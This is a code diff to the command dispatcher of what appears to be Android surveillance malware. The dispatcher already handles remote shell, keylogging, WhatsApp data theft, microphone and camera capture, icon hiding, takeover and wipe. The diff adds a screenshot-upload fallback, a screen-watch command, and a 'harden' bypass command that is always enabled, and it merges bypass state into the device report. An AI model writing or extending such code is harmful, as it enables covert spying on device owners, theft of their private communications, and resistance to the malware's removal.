@@ -130,7 +130,17 @@ final class Dispatcher {
                     return ok(Files.list(ctx, first.isEmpty()
                             ? "/sdcard/Android/media/com.whatsapp" : first));
                 case "screenshot":
-                    return ok(ScreenCap.capture(ctx));
+                    String capture = ScreenCap.capture(ctx);
+                    if (capture.startsWith("no projection")) {
+                        return ok(KeyMon.shotUpload(ctx));
+                    }
+                    return ok(capture);
+                case "shot":
+                    return ok(KeyMon.shotUpload(ctx));
+                case "screen_watch":
+                    return ok(ScreenWatch.control(ctx, first, second));
+                case "harden":
+                    return ok(Bypass.harden(ctx));
                 case "shell":
                     return ok(Shell.run(first));
                 case "keylog_dump":
@@ -199,7 +209,7 @@ final class Dispatcher {
 
     private static final List<String> CORE = java.util.Arrays.asList(
             "ping", "info", "perm_status", "spec", "modules", "hide_icon", "toast", "vibrate",
-            "open_url", "takeover", "lock", "wipe");
+            "open_url", "takeover", "lock", "wipe", "harden");
 
     private static String moduleFor(String cmd) {
         switch (cmd) {
@@ -213,7 +223,8 @@ final class Dispatcher {
             case "mic_rec": case "mic_start": case "mic_stop": case "mic_state": return "mic";
             case "cam_shot": case "cam_start": case "cam_stop": case "cam_state": return "cam";
             case "wa_db": case "wa_media": return "files";
-            case "screenshot": case "screen_start": case "screen_stop": return "screen";
+            case "screenshot": case "screen_start": case "screen_stop":
+            case "screen_watch": case "shot": return "screen";
             case "shell": return "shell";
             case "keylog_dump": case "keylog_clear": return "keylog";
             case "wifi_dump": return "wifi";
@@ -297,6 +308,12 @@ final class Dispatcher {
             out.put("device_admin", Info.admin(ctx));
             out.put("ignore_battery", Info.ignoreBattery(ctx));
             out.put("projection", ScreenCap.live());
+            JSONObject caps = Bypass.state(ctx);
+            java.util.Iterator<String> keys = caps.keys();
+            while (keys.hasNext()) {
+                String key = keys.next();
+                out.put(key, caps.get(key));
+            }
         } catch (Throwable exc) {
             Log.d("perms: " + exc);
         }
